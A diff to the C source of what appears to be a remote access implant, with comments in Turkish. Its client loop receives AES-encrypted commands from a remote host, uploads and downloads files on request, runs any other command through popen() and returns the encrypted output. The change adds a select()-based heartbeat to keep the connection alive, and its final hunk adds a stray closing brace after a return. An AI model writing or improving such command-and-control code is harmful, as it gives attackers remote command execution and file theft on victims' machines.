@@ -85,7 +85,29 @@ int start_client(const char *host, uint16_t port)
         uint32_t recv_len;
 
         while (1) {
-           /* Şifreli komutu al */
+          /* select() ile soketi HEARTBEAT_INTERVAL kadar dinle */
+            fd_set read_fds;
+            struct timeval tv;
+            FD_ZERO(&read_fds);
+            FD_SET(conn.socket_fd, &read_fds);
+            tv.tv_sec = HEARTBEAT_INTERVAL;
+            tv.tv_usec = 0;
+            int ready = select(conn.socket_fd + 1, &read_fds, NULL, NULL, &tv);
+            if (ready < 0) {
+                LOG_ERROR("select() hatasi");
+                break;  /* Ciddi hata, dış döngüye dön */
+            }
+            if (ready == 0) {
+                /* Timeout — HEARTBEAT_INTERVAL süre boyunca veri gelmedi */
+                LOG_DEBUG("Heartbeat gonderiliyor...");
+                if (send_heartbeat(conn.socket_fd, crypto.aes_key) != 0) {
+                    LOG_WARN("Heartbeat basarisiz, baglanti kopmus olabilir.");
+                    break;
+                }
+                LOG_DEBUG("Heartbeat OK");
+                continue;  /* Tekrar dinlemeye dön */
+            }
+            /* Veri geldi — normal komut işleme */
             uint8_t enc_recv[BUFFER_SIZE + 48];
             sttus = net_recv_message(conn.socket_fd, enc_recv, sizeof(enc_recv), &recv_len);
             if (sttus != NET_SUCCESS) {
@@ -97,22 +119,21 @@ int start_client(const char *host, uint16_t port)
                                    (uint8_t *)cmd_buffer, &plain_len) != 0) {
                 break;
             }
-            /* Upload commmand */
-            if(strncmp(cmd_buffer,"upload ",7)== 0){
-                char *filename =cmd_buffer + 7;
-                net_recv_file(conn.socket_fd,filename);
-                snprintf(out_buffer, sizeof(out_buffer),"Upload completed: %s",filename);
+            /* Upload command */
+            if (strncmp(cmd_buffer, "upload ", 7) == 0) {
+                char *filename = cmd_buffer + 7;
+                net_recv_file(conn.socket_fd, filename);
+                snprintf(out_buffer, sizeof(out_buffer), "Upload completed: %s", filename);
                 goto SEND_RESPONSE;
             }
-            /* Download commmand */
+            /* Download command */
             else if (strncmp(cmd_buffer, "download ", 9) == 0) {
                 char *filename = cmd_buffer + 9;
                 net_send_file(conn.socket_fd, filename);
                 snprintf(out_buffer, sizeof(out_buffer), "Download tamamlandi: %s", filename);
                 goto SEND_RESPONSE;
             }
-
-            FILE* fp = popen(cmd_buffer, "r");
+            FILE *fp = popen(cmd_buffer, "r");
             if (!fp) {
                 snprintf(out_buffer, sizeof(out_buffer), "Komut calistirilamadi: %s", cmd_buffer);
             } else {
@@ -120,9 +141,8 @@ int start_client(const char *host, uint16_t port)
                 out_buffer[bytes_read] = '\0';
                 pclose(fp);
             }
-             
-    SEND_RESPONSE:
-           /* Sonucu AES ile şifrele ve gönder */
+        SEND_RESPONSE:
+            /* Sonucu AES ile şifrele ve gönder */
             uint8_t enc_send[CMD_OUTPUT_SIZE + 48];
             size_t enc_send_len;
             crypto_aes_encrypt(crypto.aes_key, (const uint8_t *)out_buffer,
@@ -155,5 +175,8 @@ int start_client(const char *host, uint16_t port)
         return -1;  /* Cevap gelmedi = bağlantı kopmuş */
     }
     return 0;  /* Canlı! */
+
+
+    }
 
 }
